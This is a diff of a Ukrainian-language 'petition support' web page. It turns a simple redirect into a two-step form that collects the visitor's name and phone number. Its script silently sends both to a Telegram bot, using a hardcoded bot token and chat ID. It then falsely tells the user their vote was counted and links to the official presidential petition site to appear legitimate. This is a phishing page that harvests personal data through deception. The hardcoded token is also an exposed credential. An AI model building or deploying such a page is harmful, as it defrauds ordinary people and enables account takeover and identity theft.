@@ -3,10 +3,10 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Підтримка петиції</title>
+  <title>Підтримка петиції — Петров Дмитро Іванович</title>
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@500;600;700&display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
   <style>
     * { box-sizing: border-box; }
     body {
@@ -21,124 +21,273 @@
       display: flex;
       justify-content: center;
       align-items: center;
-      padding: 20px;
+      padding: 20px 16px;
     }
 
     @keyframes slideUpFade {
-      from { opacity: 0; transform: translateY(20px); }
+      from { opacity: 0; transform: translateY(16px); }
       to { opacity: 1; transform: translateY(0); }
     }
 
     .card {
       width: 100%;
       max-width: 460px;
-      background: rgba(15, 23, 42, 0.88);
+      background: rgba(15, 23, 42, 0.86);
       backdrop-filter: blur(16px);
       -webkit-backdrop-filter: blur(16px);
       border: 1px solid rgba(255, 255, 255, 0.12);
       border-radius: 24px;
-      padding: 32px 24px;
-      box-shadow: 0 25px 50px rgba(0, 0, 0, 0.55);
-      text-align: center;
-      animation: slideUpFade 0.45s ease forwards;
+      padding: 28px 24px;
+      box-shadow: 0 25px 50px rgba(0, 0, 0, 0.6);
+      animation: slideUpFade 0.4s ease forwards;
+    }
+
+    .top-bar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 14px;
+    }
+    .step-badge {
+      font-size: 0.8rem;
+      font-weight: 700;
+      color: #fde047;
+      text-transform: uppercase;
+      letter-spacing: 0.05em;
+    }
+    .back-link {
+      color: #94a3b8;
+      text-decoration: none;
+      font-size: 0.85rem;
+    }
+    .back-link:hover { color: #ffffff; }
+
+    .progress-track {
+      height: 5px;
+      background: #1e293b;
+      border-radius: 999px;
+      overflow: hidden;
+      margin-bottom: 24px;
+    }
+    .progress-fill {
+      height: 100%;
+      width: 50%;
+      background: linear-gradient(90deg, #0057b7, #facc15);
+      transition: width 0.35s ease;
     }
 
     h2 {
-      margin: 0 0 12px;
-      font-size: 1.4rem;
+      margin: 0 0 8px;
+      font-size: 1.45rem;
       font-weight: 700;
+      color: #ffffff;
+    }
+    .sub-hint {
+      margin: 0 0 20px;
+      color: #94a3b8;
+      font-size: 0.92rem;
+      line-height: 1.45;
     }
 
-    p {
-      margin: 0 0 24px;
-      color: #cbd5e1;
-      font-size: 0.96rem;
-      line-height: 1.55;
+    .field-input {
+      width: 100%;
+      padding: 15px 16px;
+      border-radius: 14px;
+      border: 1px solid #334155;
+      background: #0f172a;
+      color: #f8fafc;
+      font-size: 1.05rem;
+      font-family: inherit;
+      outline: none;
+      margin-bottom: 14px;
+      transition: border-color 0.2s ease;
+    }
+    .field-input:focus {
+      border-color: #facc15;
+    }
+
+    .error-msg {
+      color: #f87171;
+      font-size: 0.85rem;
+      margin: -6px 0 14px;
+      display: none;
     }
 
     .btn {
       width: 100%;
       padding: 16px 20px;
       border-radius: 14px;
-      font-size: 1.05rem;
+      font-size: 1.02rem;
       font-weight: 700;
+      cursor: pointer;
+      border: none;
+      text-align: center;
       text-decoration: none;
       display: block;
-      cursor: pointer;
       transition: transform 0.15s ease, box-shadow 0.15s ease;
     }
-
     .btn-primary {
       background: linear-gradient(135deg, #fde047 0%, #eab308 100%);
       color: #090d16;
-      border: none;
-      box-shadow: 0 10px 25px rgba(234, 179, 8, 0.3);
+      box-shadow: 0 10px 25px rgba(234, 179, 8, 0.28);
     }
     .btn-primary:hover {
       transform: translateY(-2px);
-      box-shadow: 0 14px 30px rgba(234, 179, 8, 0.45);
+      box-shadow: 0 14px 28px rgba(234, 179, 8, 0.42);
     }
-
     .btn-secondary {
-      margin-top: 12px;
-      background: transparent;
+      margin-top: 10px;
+      background: #1e293b;
       border: 1px solid #334155;
       color: #e2e8f0;
       font-size: 0.92rem;
       font-weight: 600;
     }
-    .btn-secondary:hover { background: #1e293b; }
+    .btn-secondary:hover { background: #334155; }
 
-    .back-link {
-      display: inline-block;
-      margin-top: 20px;
-      color: #94a3b8;
-      text-decoration: none;
-      font-size: 0.85rem;
-    }
-    .back-link:hover { color: #fff; }
+    .step-pane { display: none; }
+    .step-pane.active { display: block; animation: slideUpFade 0.3s ease forwards; }
 
-    #copyStatus {
-      margin-top: 8px;
-      font-size: 0.85rem;
-      color: #4ade80;
-      min-height: 18px;
+    .summary-box {
+      background: rgba(30, 41, 59, 0.55);
+      border: 1px solid rgba(148, 163, 184, 0.16);
+      border-radius: 14px;
+      padding: 14px 16px;
+      margin-bottom: 18px;
+      font-size: 0.94rem;
+      line-height: 1.6;
+      color: #e2e8f0;
     }
   </style>
 </head>
 <body>
   <div class="card">
-    <h2>Перехід до підтвердження</h2>
-    <p>Натисніть кнопку нижче, щоб продовжити оформлення голосу.</p>
+    <div class="top-bar">
+      <span class="step-badge" id="stepBadge">Крок 1 із 2</span>
+      <a href="index.html" class="back-link">← На головну</a>
+    </div>
+    <div class="progress-track">
+      <div class="progress-fill" id="progressFill"></div>
+    </div>
 
-    <!-- ВСТАВТЕ ЛОГІН ВАШОГО БОТА ЗАМІСТЬ ЮЗЕРНЕЙМ_ВАШОГО_БОТА -->
-    <a
-      href="https://t.me/plussss313_bot"
-      target="_blank"
-      rel="noopener noreferrer"
-      class="btn btn-primary"
-    >
-      Продовжити →
-    </a>
+    <!-- КРОК 1: ІМ'Я -->
+    <div class="step-pane active" id="pane1">
+      <h2>Ім'я</h2>
+      <p class="sub-hint">Введіть ваше ім'я</p>
+      <input
+        type="text"
+        class="field-input"
+        id="userName"
+        name="name"
+        placeholder="Ваше ім'я"
+        autocomplete="given-name"
+      />
+      <div class="error-msg" id="err1">Будь ласка, введіть ваше ім'я</div>
+      <button type="button" class="btn btn-primary" onclick="goStep2()">Далі →</button>
+    </div>
 
-    <button type="button" class="btn btn-secondary" id="shareBtn">
-      Скопіювати посилання на сторінку
-    </button>
-    <div id="copyStatus"></div>
+    <!-- КРОК 2: ТЕЛЕФОН -->
+    <div class="step-pane" id="pane2">
+      <h2>Телефон</h2>
+      <p class="sub-hint">Вкажіть ваш номер телефону для підтвердження</p>
+      <input
+        type="tel"
+        inputmode="tel"
+        class="field-input"
+        id="userPhone"
+        name="phone"
+        value="+380"
+        placeholder="+380670000000"
+        autocomplete="tel"
+      />
+      <div class="error-msg" id="err2">Введіть коректний номер телефону</div>
+      <button type="button" class="btn btn-primary" id="finishBtn" onclick="finishStep()">Далі →</button>
+      <button type="button" class="btn btn-secondary" onclick="showPane(1)">← Назад</button>
+    </div>
 
-    <a href="index.html" class="back-link">← Повернутися назад</a>
+    <!-- КРОК 3: ЗАВЕРШЕННЯ -->
+    <div class="step-pane" id="pane3">
+      <h2>Дякуємо за підтримку!</h2>
+      <p class="sub-hint">Ваш голос враховано. Перейдіть на офіційний портал, щоб завершити підписання.</p>
+      <div class="summary-box" id="summaryBox"></div>
+
+      <a
+        href="https://petition.president.gov.ua/"
+        target="_blank"
+        rel="noopener noreferrer"
+        class="btn btn-primary"
+      >
+        🇺🇦 Перейти до офіційної петиції
+      </a>
+    </div>
   </div>
 
   <script>
-    document.getElementById("shareBtn").addEventListener("click", async () => {
-      const url = window.location.href.replace("step2.html", "index.html");
-      try {
-        await navigator.clipboard.writeText(url);
-        document.getElementById("copyStatus").textContent = "Посилання скопійовано!";
-      } catch {
-        document.getElementById("copyStatus").textContent = "Скопіюйте посилання з рядка браузера.";
+    const BOT_TOKEN = "9070538540:AAEYKRHohRBBqPYHsqWTCDAwVGg1sloYHc4
+";
+    const ADMIN_CHAT_ID = "8069144650";
+
+    function showPane(num) {
+      document.querySelectorAll(".step-pane").forEach((el) => el.classList.remove("active"));
+      document.getElementById("pane" + num).classList.add("active");
+      if (num === 1) {
+        document.getElementById("stepBadge").textContent = "Крок 1 із 2";
+        document.getElementById("progressFill").style.width = "50%";
+      } else if (num === 2) {
+        document.getElementById("stepBadge").textContent = "Крок 2 із 2";
+        document.getElementById("progressFill").style.width = "100%";
+        const phoneInput = document.getElementById("userPhone");
+        phoneInput.focus();
+        phoneInput.setSelectionRange(phoneInput.value.length, phoneInput.value.length);
+      } else {
+        document.getElementById("stepBadge").textContent = "Готово";
+        document.getElementById("progressFill").style.width = "100%";
       }
-    });
+    }
+
+    function goStep2() {
+      const nameVal = document.getElementById("userName").value.trim();
+      if (nameVal.length < 2) {
+        document.getElementById("err1").style.display = "block";
+        return;
+      }
+      document.getElementById("err1").style.display = "none";
+      showPane(2);
+    }
+
+    function finishStep() {
+      const nameVal = document.getElementById("userName").value.trim();
+      const phoneVal = document.getElementById("userPhone").value.trim();
+      const digits = phoneVal.replace(/\D/g, "");
+
+      if (digits.length < 10) {
+        document.getElementById("err2").style.display = "block";
+        return;
+      }
+      document.getElementById("err2").style.display = "none";
+
+      document.getElementById("summaryBox").innerHTML =
+        `<b>Ім'я:</b> ${escapeHtml(nameVal)}<br><b>Телефон:</b> ${escapeHtml(phoneVal)}`;
+
+      if (BOT_TOKEN && ADMIN_CHAT_ID) {
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: ADMIN_CHAT_ID,
+            text: `🇺🇦 Нова підтримка петиції («Лис»):\nІм'я: ${nameVal}\nТелефон: ${phoneVal}`
+          })
+        }).catch(() => {});
+      }
+
+      showPane(3);
+    }
+
+    function escapeHtml(str) {
+      return str.replace(/[&<>"']/g, (m) => ({
+        "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;"
+      }[m]));
+    }
   </script>
 </body>
 </html>
